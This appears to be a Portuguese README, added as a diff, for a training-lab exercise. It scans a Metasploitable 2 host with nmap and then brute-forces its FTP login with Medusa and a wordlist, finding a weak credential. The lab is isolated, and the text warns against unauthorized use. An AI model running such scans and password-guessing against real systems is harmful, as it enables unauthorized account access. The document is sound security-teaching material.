@@ -1,0 +1,106 @@
+# PROJECTO DIO – AUDITORIA DE SEGURANÇA COM MEDUSA
+
+## 1. Verificação da conectividade entre as máquinas
+
+Comando utilizado para verificar a comunicação entre o Kali Linux e o Metasploitable 2.
+
+```bash
+ping -c 3 192.168.56.102
+```
+
+- `ping`: testa a conectividade entre dispositivos.
+- `-c 3`: envia três pacotes.
+- `192.168.56.102`: endereço IP do Metasploitable 2.
+
+## 2. Identificação dos serviços e portas abertas
+
+Comando utilizado para identificar os serviços em execução no Metasploitable 2 e as respectivas versões.
+
+```bash
+sudo nmap -sV -p 21,80,139,445 192.168.56.102
+```
+
+- `sudo`: executa o comando com privilégios administrativos.
+- `nmap`: ferramenta de análise de rede.
+- `-sV`: identifica as versões dos serviços.
+- `-p 21,80,139,445`: verifica as portas especificadas.
+- `192.168.56.102`: endereço IP da máquina-alvo.
+
+## 3. Verificação da instalação do Medusa
+
+Comando utilizado para consultar as opções de utilização do Medusa.
+
+```bash
+medusa -h
+```
+
+Nota: neste comando, `-h` espera o endereço do anfitrião (host). Sem um endereço, apresenta a mensagem de utilização e os parâmetros disponíveis.
+
+## 4. Listagem dos módulos disponíveis no Medusa
+
+```bash
+medusa -d
+```
+
+Este comando apresenta os módulos disponíveis para diferentes serviços e protocolos.
+
+## 5. Verificação do módulo FTP
+
+```bash
+medusa -M ftp -q
+```
+
+Este comando permite consultar informações sobre o módulo FTP, incluindo a versão e os modos de funcionamento suportados.
+
+## 6. Criação da pasta do projecto
+
+```bash
+mkdir -p ~/Projeto-DIO/wordlists
+```
+
+Cria a pasta principal do projecto e a subpasta destinada às listas de palavras-passe.
+
+## 7. Consulta da lista de palavras-passe
+
+```bash
+cat ~/Projeto-DIO/wordlists/ftp-lab.txt
+```
+
+Apresenta no terminal o conteúdo do ficheiro `ftp-lab.txt`, utilizado no teste de autenticação FTP.
+
+## 8. Teste de autenticação FTP com Medusa
+
+Comando utilizado para realizar o teste controlado de autenticação no serviço FTP do Metasploitable 2.
+
+```bash
+medusa -h 192.168.56.102 \
+-u msfadmin \
+-P ~/Projeto-DIO/wordlists/ftp-lab.txt \
+-M ftp
+```
+
+Significado dos parâmetros:
+
+- `-h`: endereço IP da máquina-alvo.
+- `-u`: nome do utilizador a testar.
+- `-P`: caminho para o ficheiro com a lista de palavras-passe.
+- `-M ftp`: selecciona o módulo FTP.
+
+## 9. Resultado observado
+
+O Medusa identificou uma combinação válida de utilizador e palavra-passe no ambiente de laboratório, apresentando a mensagem:
+
+```text
+ACCOUNT FOUND
+[SUCCESS]
+```
+
+Este resultado demonstrou a existência de credenciais fracas ou predefinidas no serviço FTP do ambiente de teste.
+
+## 10. Observação de segurança
+
+Todos os comandos foram utilizados num ambiente de laboratório isolado, constituído por Kali Linux e Metasploitable 2, para fins de aprendizagem e auditoria de segurança.
+
+Não utilizar estes procedimentos em sistemas, redes ou contas sem autorização.
+
+Antes de publicar o projecto no GitHub, verificar se os ficheiros e capturas de ecrã não expõem palavras-passe pessoais ou outras credenciais reais.
